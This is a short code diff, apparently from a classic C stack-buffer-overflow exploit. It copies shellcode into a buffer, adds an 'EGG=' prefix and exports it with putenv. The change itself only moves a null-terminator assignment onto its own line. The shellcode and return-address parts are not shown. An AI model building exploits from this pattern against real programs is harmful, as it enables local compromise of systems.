@@ -83,7 +83,9 @@ void main(int argc, char *argv[]) {
     ptr += 4;
 
     for (i = 0; i < strlen(shellcode); i++)
-        *(ptr++) = shellcode[i]; buff[bsize - 1] = '\0';
+        *(ptr++) = shellcode[i]; 
+
+    buff[bsize - 1] = '\0';
 
     memcpy(buff,"EGG=",4); 
     putenv(buff); 
